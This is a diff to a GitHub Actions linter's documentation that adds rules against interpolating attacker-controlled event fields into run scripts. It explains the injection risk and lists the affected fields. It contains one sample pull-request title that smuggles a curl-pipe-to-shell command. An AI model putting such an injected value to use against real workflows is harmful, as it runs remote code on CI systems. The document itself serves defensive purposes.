@@ -23,12 +23,15 @@ rules:
     action_run_no_secret_transform: true
     action_run_no_unmasked_secret_output: true
     action_run_no_credentials_print: true
+    workflow_run_no_untrusted_input_interpolation: true
+    action_run_no_untrusted_input_interpolation: true
     warning_only:
       - workflow_permissions_required
       - workflow_permissions_write_allowed
       - workflow_secrets_inherit_allowed_for
       - workflow_run_no_env_dump
-      # ... and the other workflow_run_no_* and action_run_no_* rules
+      # ... and the other workflow_run_no_* and action_run_no_* rules, including
+      # workflow_run_no_untrusted_input_interpolation and action_run_no_untrusted_input_interpolation
 ```
 
 |Rule|Description|Value|
@@ -42,6 +45,7 @@ rules:
 |workflow_run_no_secret_transform, action_run_no_secret_transform|Checks for secrets that are changed, e.g. with `base64`, `jq` or `${TOKEN:0:4}`, and printed: GitHub does not mask the result.|`bool`|
 |workflow_run_no_unmasked_secret_output, action_run_no_unmasked_secret_output|Checks for values that GitHub does not mask, e.g. tokens obtained in the step, written to `GITHUB_OUTPUT`, `GITHUB_ENV` or `GITHUB_STATE` without `::add-mask::`.|`bool`|
 |workflow_run_no_credentials_print, action_run_no_credentials_print|Checks for commands that print credentials, e.g. `aws ecr get-login-password` or `gh auth token`, when their output goes to the log instead of a variable or another command.|`bool`|
+|workflow_run_no_untrusted_input_interpolation, action_run_no_untrusted_input_interpolation|Checks for data that anyone can set, e.g. the title of a pull request or the body of a comment, put straight into a `run` script or into the `script` of `actions/github-script` with `${{ }}`, which allows injecting code. See [below](#untrusted-input-in-run).|`bool`|
 
 ### workflow_permissions_required
 
@@ -136,3 +140,43 @@ Limitations:
 * Scripts in separate files, e.g. `run: ./deploy.sh`, are not checked, nor are `eval` and variables referenced
   indirectly.
 * Errors name the job and the step (its `id`, `name` or number), as they have no line numbers.
+
+### Untrusted input in run
+
+GitHub puts the value of a `${{ }}` expression into the script before the script is run. When the value can be set by
+anyone, for example the title of a pull request from a fork, it can contain code, e.g. a title like
+`"; curl https://example.com/x.sh | sh; echo "`. `workflow_run_no_untrusted_input_interpolation` and
+`action_run_no_untrusted_input_interpolation` report such expressions in `run` (any shell) and in the `script` of
+`actions/github-script`. Pass the value in `env` instead: an environment variable is not code.
+
+```yaml
+# reported
+- run: echo "${{ github.event.pull_request.title }}"
+
+# not reported
+- env:
+    TITLE: ${{ github.event.pull_request.title }}
+  run: echo "$TITLE"
+```
+
+These fields, and the objects that contain them (e.g. `toJSON(github.event)`), are reported, also inside functions
+(e.g. `format()`) and with indexes (e.g. `github.event.commits[0].message`):
+
+* `github.head_ref`
+* `github.event.issue`, `github.event.pull_request` and `github.event.discussion`: `title` and `body`
+* `github.event.comment.body`, `github.event.review.body`, `github.event.review_comment.body`
+* `github.event.pull_request.head`: `ref`, `label`, `repo.default_branch`, `repo.description`, `repo.homepage`
+* `github.event.pages.*.page_name`
+* `github.event.commits.*` and `github.event.head_commit`: `message`, author's and committer's `name` and `email`
+* `head_commit` of `github.event.merge_group` and `github.event.workflow_run`: `message`, author's `name` and `email`
+* `github.event.workflow_run`: `head_branch`, `display_title`, `pull_requests.*.head.ref`
+
+Fields that only people with write access can set, e.g. `github.event.pull_request.number`, `head.sha` or
+`github.ref_name`, are not reported.
+
+Limitations:
+
+* Untrusted data passed on, e.g. in an output of a step (`steps.*.outputs`) or an input of an action or a reusable
+  workflow (`inputs.*`), is not followed.
+* `if` and `with` of other actions are not checked, as they are not run as code.
+
